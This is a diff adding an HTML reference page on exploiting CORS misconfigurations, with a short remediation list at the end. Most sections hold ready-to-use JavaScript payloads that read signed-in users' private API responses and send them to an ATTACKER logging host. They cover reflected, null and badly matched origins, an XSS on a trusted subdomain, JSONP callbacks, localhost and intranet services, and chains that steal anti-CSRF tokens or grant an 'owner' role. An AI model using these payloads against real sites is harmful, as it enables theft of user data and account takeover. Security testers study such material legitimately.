@@ -1,0 +1,266 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CORS misconfiguration — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">CO<span>RS</span></div>
+  <span class="tag">CORS reference · by policy</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>CORS misconfiguration — Reference</h1>
+    <div class="sub">Read the response headers, find who is allowed to read, become that somebody</div>
+  </div>
+  <div id="content">
+<p>A practical reference for finding and exploiting <strong>CORS misconfigurations</strong>: an API that lets other websites read what it returns to a signed-in user. Use only on systems you are authorized to test. <code>TARGET</code> is the vulnerable site and <code>ATTACKER</code> a server you control.</p>
+<h1 id="how-it-works-in-five-lines">How it works, in five lines</h1>
+<pre><code><span class="ln">1. The same-origin policy: a page may SEND requests anywhere, but may only READ answers from its own origin.</span><span class="ln">2. CORS is the server making exceptions: "pages from this origin may read me".</span><span class="ln">3. Access-Control-Allow-Origin (ACAO) names the origin. Access-Control-Allow-Credentials: true (ACAC)</span><span class="ln">   extends the permission to requests that carry cookies.</span><span class="ln">4. With cookies, ACAO must be one exact origin: "*" is refused by the browser.</span><span class="ln">5. So servers that want "everybody, with cookies" copy the Origin header into ACAO. That is the bug.</span></code></pre>
+<p>Origin means scheme + host + port. <code>http://a.test</code>, <code>https://a.test</code> and <code>http://a.test:8080</code> are three origins.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln"><span class="c-cmt"># 1. Find endpoints that return something private while you are signed in (keys, profile, tokens).</span></span><span class="ln"><span class="c-cmt"># 2. Ask again with an Origin header and read the answer's headers:</span></span><span class="ln">curl -s -i https://TARGET/api/account -H 'Cookie: session=...' -H 'Origin: https://attacker.example' | grep -i '^access-control'</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># 3. Try the origins in the table below until you know the rule.</span></span><span class="ln"><span class="c-cmt"># 4. Build the page, open it in a browser where you are signed in, read the console if it fails.</span></span></code></pre>
+<table>
+<thead><tr><th>Origin you send</th><th>If it comes back in ACAO (with ACAC: true)</th><th>Section</th></tr></thead>
+<tbody>
+<tr><td><code>https://attacker.example</code></td><td>Any origin is trusted</td><td><a href="#reflected-origin">Reflected origin</a></td></tr>
+<tr><td><code>null</code></td><td>Sandboxed documents are trusted</td><td><a href="#null-origin">null</a></td></tr>
+<tr><td><code>https://TARGET.attacker.example</code></td><td>Prefix match</td><td><a href="#bad-matching">Bad matching</a></td></tr>
+<tr><td><code>https://attackerTARGET</code></td><td>Suffix match</td><td><a href="#bad-matching">Bad matching</a></td></tr>
+<tr><td><code>https://anything.TARGET</code></td><td>Every subdomain is trusted</td><td><a href="#trusted-origin-with-a-bug">Trusted origin with a bug</a></td></tr>
+<tr><td><code>http://TARGET</code> (plain HTTP)</td><td>Trusts an origin that an attacker on the network can forge</td><td><a href="#trusted-origin-with-a-bug">Trusted origin with a bug</a></td></tr>
+<tr><td>nothing, but ACAO is <code>*</code></td><td>Readable without cookies</td><td><a href="#wildcard">Wildcard</a></td></tr>
+</tbody>
+</table>
+<h1 id="reading">Reading</h1>
+<h2 id="reflected-origin">Reflected origin</h2>
+<pre><code><span class="ln">&lt;script&gt;</span><span class="ln">fetch('https://TARGET/api/account', {credentials: 'include'})</span><span class="ln">  .then(r =&gt; r.text())</span><span class="ln">  .then(t =&gt; fetch('https://ATTACKER/log', {method: 'POST', body: t}));</span><span class="ln">&lt;/script&gt;</span></code></pre>
+<p>The same with <code>XMLHttpRequest</code>, for old targets:</p>
+<pre><code><span class="ln">var x = new XMLHttpRequest();</span><span class="ln">x.onload = function () { new Image().src = 'https://ATTACKER/log?d=' + encodeURIComponent(x.responseText); };</span><span class="ln">x.open('GET', 'https://TARGET/api/account'); x.withCredentials = true; x.send();</span></code></pre>
+<h2 id="null-origin">null</h2>
+<p><code>Origin: null</code> is sent by sandboxed frames, <code>data:</code> and <code>file:</code> pages and some redirects. Developers add it to allowlists to make local files or apps work.</p>
+<pre><code><span class="ln">&lt;iframe sandbox="allow-scripts" srcdoc="&lt;script&gt;</span><span class="ln">  fetch('https://TARGET/api/billing', {credentials: 'include'})</span><span class="ln">    .then(r =&gt; r.text())</span><span class="ln">    .then(t =&gt; fetch('https://ATTACKER/log', {method: 'POST', body: t}));</span><span class="ln">&lt;/script&gt;"&gt;&lt;/iframe&gt;</span></code></pre>
+<blockquote>
+<p>Leave <code>allow-same-origin</code> out: with it the frame gets your page's origin again.</p>
+</blockquote>
+<h2 id="bad-matching">Bad matching</h2>
+<p>The allowlist is a string comparison written in a hurry. Find which one.</p>
+<table>
+<thead><tr><th>Check in the code</th><th>Origin that passes</th></tr></thead>
+<tbody>
+<tr><td>starts with <code>https://target.com</code></td><td><code>https://target.com.attacker.example</code></td></tr>
+<tr><td>ends with <code>target.com</code></td><td><code>https://attackertarget.com</code></td></tr>
+<tr><td>contains <code>target.com</code></td><td><code>https://target.com.attacker.example</code> (an origin has no path: the match has to be in the host name)</td></tr>
+<tr><td>regex with an unescaped dot: <code>^https://api.target.com$</code></td><td><code>https://apiXtarget.com</code></td></tr>
+<tr><td>regex without anchors</td><td>anything that contains a match</td></tr>
+</tbody>
+</table>
+<p>The page has to be served from a host with that name. Register it, or in a lab use a name that already points to your server: every name under <code>.localhost</code> resolves to the loopback address.</p>
+<pre><code><span class="ln">&lt;script&gt;</span><span class="ln">if (location.hostname !== 'target.com.attacker.example') {</span><span class="ln">  location = 'https://target.com.attacker.example' + location.pathname;   // move to the look-alike host</span><span class="ln">} else {</span><span class="ln">  fetch('https://target.com/api/domains', {credentials: 'include'})</span><span class="ln">    .then(r =&gt; r.text()).then(t =&gt; fetch('https://ATTACKER/log', {method: 'POST', body: t}));</span><span class="ln">}</span><span class="ln">&lt;/script&gt;</span></code></pre>
+<h2 id="trusted-origin-with-a-bug">Trusted origin with a bug</h2>
+<p>A correct allowlist trusts other sites, and their bugs come with them. A script running on a trusted origin reads the API as if it were the application itself.</p>
+<pre><code><span class="ln"><span class="c-cmt"># The trusted site has an XSS: send the victim there with your script in the address</span></span><span class="ln">https://status.TARGET/?incident=&lt;script&gt;</span><span class="ln">  fetch('https://TARGET/api/admin', {credentials: 'include'})</span><span class="ln">    .then(r =&gt; r.text()).then(t =&gt; fetch('https://ATTACKER/log', {method: 'POST', body: t}))</span><span class="ln">&lt;/script&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Also worth checking on every trusted origin:</span></span><span class="ln"><span class="c-cmt">#   a subdomain that points nowhere (takeover) · user uploads served as HTML · an open redirect is not enough</span></span><span class="ln"><span class="c-cmt">#   plain http:// in the allowlist: anyone on the victim's network can answer for that origin</span></span></code></pre>
+<blockquote>
+<p>A payload inside another page's script block must not contain a literal <code>&lt;/script&gt;</code>. Write <code>&lt;\/script&gt;</code> or build the string in pieces.</p>
+</blockquote>
+<h2 id="wildcard">Wildcard</h2>
+<p><code>Access-Control-Allow-Origin: *</code> is fine for public data. It is a finding when the data is private for another reason than a cookie: the service is on an internal network, on the user's own machine, or trusts the client's IP address.</p>
+<pre><code><span class="ln">&lt;script&gt;</span><span class="ln"><span class="c-cmt">// no credentials: the browser's position on the network is the authentication</span></span><span class="ln">fetch('http://127.0.0.1:8149/').then(r =&gt; r.text())</span><span class="ln">  .then(t =&gt; fetch('https://ATTACKER/log', {method: 'POST', body: t}));</span><span class="ln"><span class="c-cmt">// 10.0.0.5, 192.168.1.1, intranet.corp ... anything the victim can reach and you cannot</span></span><span class="ln">&lt;/script&gt;</span></code></pre>
+<p>Read the front page first, then follow what it lists.</p>
+<h2 id="jsonp">JSONP: reading without CORS</h2>
+<p>Older than CORS and never switched off. If an endpoint wraps its answer in a function you name, any page can load it as a script and receive the data.</p>
+<pre><code><span class="ln">&lt;script&gt;function grab(data) { fetch('https://ATTACKER/log', {method: 'POST', body: JSON.stringify(data)}); }&lt;/script&gt;</span><span class="ln">&lt;script src="https://TARGET/api/usage?callback=grab"&gt;&lt;/script&gt;</span></code></pre>
+<p>Look for <code>callback=</code>, <code>jsonp=</code>, <code>cb=</code>, and for <code>.js</code> files that contain data about the user.</p>
+<h1 id="acting">Acting</h1>
+<h2 id="writing">Writing: PUT, JSON and custom headers</h2>
+<p>Requests that a plain form could not send (methods other than GET and POST, <code>Content-Type: application/json</code>, custom headers) are preceded by a <strong>preflight</strong>: an <code>OPTIONS</code> request, without cookies, asking for permission.</p>
+<pre><code><span class="ln">curl -s -i -X OPTIONS https://TARGET/api/team/members \</span><span class="ln">  -H 'Origin: https://attacker.example' \</span><span class="ln">  -H 'Access-Control-Request-Method: PUT' -H 'Access-Control-Request-Headers: content-type'</span><span class="ln"><span class="c-cmt"># look for: Access-Control-Allow-Origin, -Methods, -Headers, -Credentials</span></span></code></pre>
+<p>If the preflight says yes to your origin, the API can be driven from your page:</p>
+<pre><code><span class="ln">fetch('https://TARGET/api/team/members', {</span><span class="ln">  method: 'PUT', credentials: 'include',</span><span class="ln">  headers: {'Content-Type': 'application/json'},</span><span class="ln">  body: JSON.stringify({member: 'me', role: 'owner'})</span><span class="ln">});</span></code></pre>
+<h2 id="read-then-act">Read the token, then act</h2>
+<p>Anti-CSRF tokens assume that other sites cannot read the page. With CORS open, they can.</p>
+<pre><code><span class="ln">fetch('https://TARGET/settings', {credentials: 'include'}).then(r =&gt; r.text()).then(page =&gt; {</span><span class="ln">  const token = page.match(/name="csrf" value="([^"]+)"/)[1];</span><span class="ln">  return fetch('https://TARGET/settings/export', {</span><span class="ln">    method: 'POST', credentials: 'include',</span><span class="ln">    headers: {'Content-Type': 'application/x-www-form-urlencoded'},</span><span class="ln">    body: 'csrf=' + encodeURIComponent(token)</span><span class="ln">  });</span><span class="ln">}).then(r =&gt; r.text()).then(t =&gt; fetch('https://ATTACKER/log', {method: 'POST', body: t}));</span></code></pre>
+<h1 id="when-it-does-not-work">When it does not work</h1>
+<p>Open <strong>your</strong> page in your own browser, signed in to the target, and read the console.</p>
+<table>
+<thead><tr><th>Console says</th><th>Meaning</th></tr></thead>
+<tbody>
+<tr><td>No 'Access-Control-Allow-Origin' header is present</td><td>Your origin is not accepted: look for the rule</td></tr>
+<tr><td>...must not be the wildcard '*' when the request's credentials mode is 'include'</td><td>Only readable without cookies: drop <code>credentials</code></td></tr>
+<tr><td>...'Access-Control-Allow-Credentials' header ... must be 'true'</td><td>You can read what an anonymous visitor sees, nothing more</td></tr>
+<tr><td>The answer is the login page</td><td>The cookie did not travel: <code>SameSite=Lax</code> or <code>Strict</code>, or third-party cookies are blocked in this browser</td></tr>
+<tr><td>Method PUT is not allowed by Access-Control-Allow-Methods</td><td>The preflight does not allow the method</td></tr>
+</tbody>
+</table>
+<blockquote>
+<p>Cookies decide half of this. A credentialed cross-site <code>fetch</code> only carries cookies marked <code>SameSite=None; Secure</code>, and only in browsers that still send third-party cookies. A request from a sibling subdomain is same-site and always carries them.</p>
+</blockquote>
+<h1 id="remediation">Remediation</h1>
+<ul>
+<li>Keep an exact allowlist of origins and compare whole strings. No prefix, suffix or regex shortcuts.</li>
+<li>Never reflect the Origin header, and never put <code>null</code> in the list.</li>
+<li>Send <code>Access-Control-Allow-Credentials: true</code> only where a trusted origin really needs cookies.</li>
+<li><code>Vary: Origin</code> whenever the answer depends on the Origin, so caches do not mix them up.</li>
+<li>Trusting an origin means trusting every bug on it: keep the list short.</li>
+<li>Internal and local services need authentication of their own. <code>*</code> plus "nobody can reach it" is</li>
+</ul>
+<p>not access control, because the user's browser can reach it.</p>
+<ul>
+<li>Remove JSONP endpoints. Session cookies: <code>SameSite=Lax</code> or <code>Strict</code> unless cross-site use is a</li>
+</ul>
+<p>feature.</p>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
